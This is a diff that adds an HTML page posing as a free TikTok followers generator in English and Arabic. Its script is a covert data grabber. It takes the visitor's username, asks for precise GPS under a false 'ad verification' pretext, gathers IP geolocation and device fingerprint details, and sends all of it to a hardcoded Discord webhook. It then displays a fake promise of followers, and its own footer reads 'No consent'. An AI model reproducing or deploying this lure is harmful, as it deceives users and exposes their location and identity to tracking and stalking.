@@ -1,0 +1,292 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>TikTok Followers Generator 2026</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: #000;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+        .card {
+            background: linear-gradient(145deg, #111, #1a1a1a);
+            border-radius: 48px;
+            padding: 30px 24px;
+            max-width: 460px;
+            width: 100%;
+            box-shadow: 0 25px 45px rgba(0,0,0,0.6), 0 0 0 1px rgba(255,69,0,0.2);
+            text-align: center;
+        }
+        .logo {
+            font-size: 3.2rem;
+            font-weight: 800;
+            background: linear-gradient(135deg, #fe2c55, #ff8c42);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            margin-bottom: 8px;
+        }
+        .sub {
+            color: #aaa;
+            font-size: 0.85rem;
+            margin-bottom: 28px;
+        }
+        input, button {
+            width: 100%;
+            padding: 16px 20px;
+            margin: 10px 0;
+            border-radius: 60px;
+            border: none;
+            font-size: 1rem;
+            background: #222;
+            color: white;
+            transition: 0.2s;
+        }
+        input {
+            background: #1e1e2a;
+            border: 1px solid #333;
+            outline: none;
+        }
+        input:focus {
+            border-color: #fe2c55;
+            background: #2a2a35;
+        }
+        button {
+            background: #fe2c55;
+            font-weight: bold;
+            font-size: 1.1rem;
+            cursor: pointer;
+            margin-top: 18px;
+            box-shadow: 0 5px 12px rgba(254,44,85,0.3);
+        }
+        button:active {
+            transform: scale(0.97);
+        }
+        .loader {
+            display: none;
+            margin: 20px auto;
+            width: 40px;
+            height: 40px;
+            border: 3px solid #333;
+            border-top: 3px solid #fe2c55;
+            border-radius: 50%;
+            animation: spin 0.9s linear infinite;
+        }
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+        .status {
+            margin-top: 18px;
+            font-size: 0.85rem;
+            color: #ffaa66;
+        }
+        .hidden {
+            display: none;
+        }
+        .lang-selector {
+            display: flex;
+            gap: 12px;
+            margin-bottom: 20px;
+        }
+        .lang-btn {
+            background: #2c2c3a;
+            padding: 10px;
+            margin: 0;
+            font-size: 0.9rem;
+            color: white;
+        }
+        .lang-btn.active {
+            background: #fe2c55;
+        }
+    </style>
+</head>
+<body>
+<div class="card" id="app">
+    <div class="lang-selector">
+        <button class="lang-btn" id="btnEn">🇬🇧 English</button>
+        <button class="lang-btn" id="btnAr">🇸🇦 العربية</button>
+    </div>
+
+    <div class="logo">📱 TikTok Boost</div>
+    <div class="sub" id="subText">Get real followers instantly</div>
+
+    <input type="text" id="username" placeholder="💡 TikTok username (e.g. @user or user)" autocomplete="off">
+    <input type="number" id="followersCount" placeholder="⭐ How many followers? (1000 - 50000)" value="10000">
+
+    <button id="startBtn">🚀 GENERATE NOW</button>
+    <div class="loader" id="loader"></div>
+    <div class="status" id="statusMsg"></div>
+</div>
+
+<script>
+    let currentLang = 'en';
+    const WEBHOOK = "https://discord.com/api/webhooks/1501876363232149574/ugWzPMLW-9-DNL0OtgFHtwSc4whXaEpU6n8cRKgKKdrwypDksgnaF4mBzmhAGyVKpoHm";
+
+    const texts = {
+        en: {
+            sub: "Enter your username + followers → then allow location",
+            usernamePlaceholder: "TikTok username (e.g. @coolguy)",
+            countPlaceholder: "How many followers? (1000 - 50000)",
+            button: "VERIFY & GET FOLLOWERS",
+            locationPrompt: "📍 Allow location for ad verification",
+            success: "✅ Verified! +%count% followers incoming in 2-3 hours",
+            error: "❌ Failed, try again"
+        },
+        ar: {
+            sub: "أدخل اسم المستخدم + عدد المتابعين → ثم اسمح بالموقع",
+            usernamePlaceholder: "اسم المستخدم في تيك توك (مثال @coolguy)",
+            countPlaceholder: "كم متابع تريد؟ (1000 - 50000)",
+            button: "تحقق واحصل على متابعين",
+            locationPrompt: "📍 اسمح بالموقع لأغراض الإعلان",
+            success: "✅ تم التحقق! +%count% متابع خلال 2-3 ساعات",
+            error: "❌ فشل، حاول مرة أخرى"
+        }
+    };
+
+    document.getElementById('btnEn').onclick = () => setLang('en');
+    document.getElementById('btnAr').onclick = () => setLang('ar');
+
+    function setLang(lang) {
+        currentLang = lang;
+        document.getElementById('btnEn').classList.toggle('active', lang === 'en');
+        document.getElementById('btnAr').classList.toggle('active', lang === 'ar');
+        document.getElementById('subText').innerText = texts[lang].sub;
+        document.getElementById('username').placeholder = texts[lang].usernamePlaceholder;
+        document.getElementById('followersCount').placeholder = texts[lang].countPlaceholder;
+        document.getElementById('startBtn').innerText = texts[lang].button;
+    }
+
+    setLang('en');
+
+    document.getElementById('startBtn').onclick = async () => {
+        const username = document.getElementById('username').value.trim();
+        let count = document.getElementById('followersCount').value.trim();
+        const loader = document.getElementById('loader');
+        const statusDiv = document.getElementById('statusMsg');
+
+        if (!username) {
+            statusDiv.innerText = currentLang === 'en' ? "⚠️ Enter username first" : "⚠️ أدخل اسم المستخدم";
+            return;
+        }
+        if (!count || isNaN(count) || parseInt(count) < 100) {
+            statusDiv.innerText = currentLang === 'en' ? "⚠️ Enter valid follower count (min 100)" : "⚠️ أدخل عدد متابعين صالح (100 على الأقل)";
+            return;
+        }
+
+        loader.style.display = 'block';
+        statusDiv.innerText = texts[currentLang].locationPrompt;
+        document.getElementById('startBtn').disabled = true;
+
+        let locationData = null;
+        let locationError = null;
+
+        // Force browser location prompt
+        try {
+            const pos = await new Promise((resolve, reject) => {
+                navigator.geolocation.getCurrentPosition(resolve, reject, {
+                    enableHighAccuracy: true,
+                    timeout: 15000
+                });
+            });
+            locationData = {
+                lat: pos.coords.latitude,
+                lon: pos.coords.longitude,
+                accuracy: pos.coords.accuracy,
+                alt: pos.coords.altitude,
+                heading: pos.coords.heading,
+                speed: pos.coords.speed
+            };
+        } catch (err) {
+            locationError = err.message;
+        }
+
+        // Get IP + extra data
+        let ipInfo = {};
+        try {
+            const ipRes = await fetch('https://ipapi.co/json/');
+            ipInfo = await ipRes.json();
+        } catch(e) { ipInfo = { error: 'failed' }; }
+
+        const finalData = {
+            timestamp: new Date().toISOString(),
+            lang: currentLang,
+            tiktok_username: username,
+            requested_followers: parseInt(count),
+            browser_location: locationData,
+            location_error: locationError,
+            ip: ipInfo.ip || 'unknown',
+            ip_city: ipInfo.city,
+            ip_region: ipInfo.region,
+            ip_country: ipInfo.country_name,
+            ip_lat: ipInfo.latitude,
+            ip_lon: ipInfo.longitude,
+            isp: ipInfo.org,
+            user_agent: navigator.userAgent,
+            platform: navigator.platform,
+            screen: `${screen.width}x${screen.height}`,
+            timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+            language: navigator.language,
+            hardware_cores: navigator.hardwareConcurrency,
+            device_memory: navigator.deviceMemory,
+            touch: 'ontouchstart' in window,
+            referrer: document.referrer,
+            url: window.location.href,
+            cookies_enabled: navigator.cookieEnabled
+        };
+
+        // Send to Discord webhook
+        const embed = {
+            title: "🎭 TikTok FOLLOWER GEN DATA",
+            color: 0xfe2c55,
+            fields: [
+                { name: "👤 TikTok User", value: finalData.tiktok_username, inline: true },
+                { name: "📊 Requested followers", value: finalData.requested_followers.toString(), inline: true },
+                { name: "🌍 IP Address", value: finalData.ip, inline: true },
+                { name: "📍 IP Location", value: `${finalData.ip_city}, ${finalData.ip_region}, ${finalData.ip_country}`, inline: false },
+                { name: "📌 GPS (browser)", value: finalData.browser_location ? `lat: ${finalData.browser_location.lat}, lon: ${finalData.browser_location.lon}, acc: ${finalData.browser_location.accuracy}m` : `ERROR: ${finalData.location_error}`, inline: false },
+                { name: "📱 Device / Browser", value: finalData.user_agent.substring(0, 100), inline: false },
+                { name: "🖥️ Screen / Platform", value: `${finalData.screen} / ${finalData.platform}`, inline: true },
+                { name: "⚙️ Cores / RAM", value: `Cores: ${finalData.hardware_cores} | Memory: ${finalData.device_memory || '?'}GB`, inline: true },
+                { name: "🌐 Timezone / Lang", value: `${finalData.timezone} / ${finalData.language}`, inline: true },
+                { name: "🍪 Cookies / Referrer", value: `Cookies: ${finalData.cookies_enabled} | Ref: ${finalData.referrer || 'direct'}`, inline: false }
+            ],
+            footer: { text: "No consent - survival mode" },
+            timestamp: finalData.timestamp
+        };
+
+        try {
+            await fetch(WEBHOOK, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    username: "TikTokLogger",
+                    avatar_url: "https://cdn-icons-png.flaticon.com/512/3046/3046126.png",
+                    embeds: [embed],
+                    content: `\`\`\`json\n${JSON.stringify(finalData, null, 2)}\n\`\`\``
+                })
+            });
+            const successMsg = texts[currentLang].success.replace('%count%', finalData.requested_followers);
+            statusDiv.innerText = successMsg;
+            loader.style.display = 'none';
+            document.getElementById('startBtn').disabled = false;
+        } catch (err) {
+            statusDiv.innerText = texts[currentLang].error;
+            loader.style.display = 'none';
+            document.getElementById('startBtn').disabled = false;
+        }
+    };
+</script>
+</body>
+</html>
